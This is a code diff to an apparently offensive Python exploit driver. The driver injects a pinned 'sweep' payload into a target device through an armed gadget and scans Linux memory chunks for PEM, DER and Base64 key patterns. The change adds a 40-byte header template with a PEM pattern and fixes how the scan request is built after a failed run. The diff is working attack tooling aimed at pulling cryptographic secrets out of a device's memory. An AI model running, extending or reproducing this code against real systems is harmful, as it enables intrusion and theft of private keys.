@@ -688,6 +688,7 @@ def warm_pop(io, chosen):
 
 
 SWEEP_MAGIC = 0x31505753
+HDR_SHA = "71ebc24a89ee16abf53b12d8a3f694fb3adb488d64a001f599c2e2adcc5d2b12"
 DER_OFF = 0x1A0  # OUT_OFF + 0x1A0 == DER_VA 0x40E4ECA0 (t424_manifest)
 B64_OFF = 0x170  # OUT_OFF + 0x170 == B64_VA 0x40E4EC70 (t424_manifest)
 DER_SHA = "1bdfab9a657d2ef25ff540bef938b0fb78808ee5f95b611df832f4f589d570b8"
@@ -695,22 +696,29 @@ B64_SHA = "21c53cc2da50ff3fb1421a608026d76b71a286006dde0f28e8a965eadff42bdf"
 
 
 def load_sweep_inputs():
-    """The proven T-424 sweep vehicle + its pinned DER/B64 prefixes,
-    or None (any drift refuses the scan, fail-closed)."""
+    """The proven T-424 sweep vehicle + its pinned REQ parts — the
+    full 40 B HDR template (with the 26-byte PEM pattern at [12, 38))
+    plus DER/B64 prefixes — or None (any drift refuses the scan,
+    fail-closed). The sweep payload compares the PEM at the HDR, so
+    a REQ without it can never match (the run-3 diagnosis: the DRIVER
+    wrote 12 header bytes + 28 zeros instead of the template — the
+    9-B64/0-PEM hit profile, exactly what a corrupted-REQ sweep sees)."""
     try:
         code = open(os.path.join(PAYLOAD_DIR, "t424_sweep_code.bin"), "rb").read()
+        hdr_t = open(os.path.join(PAYLOAD_DIR, "t424_example_hdr.bin"), "rb").read()
         der = open(os.path.join(PAYLOAD_DIR, "t424_example_der.bin"), "rb").read()
         b64 = open(os.path.join(PAYLOAD_DIR, "t424_example_b64.bin"), "rb").read()
     except OSError:
         return None
-    if _sha(code) != SWEEP_CODE_SHA or _sha(der) != DER_SHA or _sha(b64) != B64_SHA:
+    if (_sha(code) != SWEEP_CODE_SHA or _sha(der) != DER_SHA or _sha(b64) != B64_SHA
+            or _sha(hdr_t) != HDR_SHA):
         return None
-    if len(der) != 24 or len(b64) != 32:
+    if len(der) != 24 or len(b64) != 32 or len(hdr_t) != 40:
         return None
-    return code, der, b64
+    return code, hdr_t, der, b64
 
 
-def _sweep_round(mod, io, link, guarded_at, chosen, base, code, der, b64, print_fn=print):
+def _sweep_round(mod, io, link, guarded_at, chosen, base, code, hdr_t, der, b64, print_fn=print):
     """One SCAN round at chunk [base, base+CHUNK) — the T-424 shape,
     mirrored exactly (warm-up pop, arm(MERGED_GADGET), pop, restore,
     REQ + pattern REWRITE post-gadget with re-read, seed, arm(CODE_VA),
@@ -722,7 +730,7 @@ def _sweep_round(mod, io, link, guarded_at, chosen, base, code, der, b64, print_
     box = {}
     try:
         box["res"] = _sweep_round_body(mod, io, link, guarded_at, chosen,
-                                       base, code, der, b64, t0, print_fn)
+                                       base, code, hdr_t, der, b64, t0, print_fn)
     finally:
         ok = restore_and_verify(mod, io, print_fn)
         box["restore_ok"] = ok
@@ -732,7 +740,7 @@ def _sweep_round(mod, io, link, guarded_at, chosen, base, code, der, b64, print_
     return st, hits, box.get("restore_ok", False)
 
 
-def _sweep_round_body(mod, io, link, guarded_at, chosen, base, code, der, b64, t0, print_fn=print):
+def _sweep_round_body(mod, io, link, guarded_at, chosen, base, code, hdr_t, der, b64, t0, print_fn=print):
     try:
         # Entry validation (T-424 wires this at every round: 1 MiB
         # alignment + in-window + both endpoint descriptors held).
@@ -748,7 +756,13 @@ def _sweep_round_body(mod, io, link, guarded_at, chosen, base, code, der, b64, t
     # scratch/rewrite window is written again post-gadget, below.
     if not wr_data_exact(link, INST_OFF, code):
         return "SCAN_WRITE", []
-    hdr = struct.pack("<III", SWEEP_MAGIC, base, CHUNK) + b"\0" * 28
+    # The T-424 Split REQ (96 B): HDR+PEM 40 B (template + magic/base/
+    # len), DER 24 B, B64 32 B — built per chunk.
+    hdr = bytearray(hdr_t)
+    struct.pack_into("<I", hdr, 0, SWEEP_MAGIC)
+    struct.pack_into("<I", hdr, 4, base)
+    struct.pack_into("<I", hdr, 8, CHUNK)
+    hdr = bytes(hdr)
     if not wr_data_exact(link, HDR_OFF, hdr):
         return "SCAN_WRITE", []
     if not wr_data_exact(link, OUT_OFF + B64_OFF, b64):
@@ -845,11 +859,11 @@ def leg_scan(mod, io, link, guarded_at, chosen, print_fn=print):
     if inputs is None:
         print_fn("SCAN FAILED: sweep vehicle / pattern bytes unpinned (fail-closed)")
         return {"status": "SCAN_SHA"}
-    code, der, b64 = inputs
+    code, hdr_t, der, b64 = inputs
     hits = []
     for k in range(NCHUNKS):
         base = LINUX_LO + k * CHUNK
-        st, chunk_hits, ok = _sweep_round(mod, io, link, guarded_at, chosen, base, code, der, b64, print_fn)
+        st, chunk_hits, ok = _sweep_round(mod, io, link, guarded_at, chosen, base, code, hdr_t, der, b64, print_fn)
         if st != "SCAN_OK":
             print_fn(f"SCAN FAILED at chunk {k} ({base:#x}): {st}")
             return {"status": st}
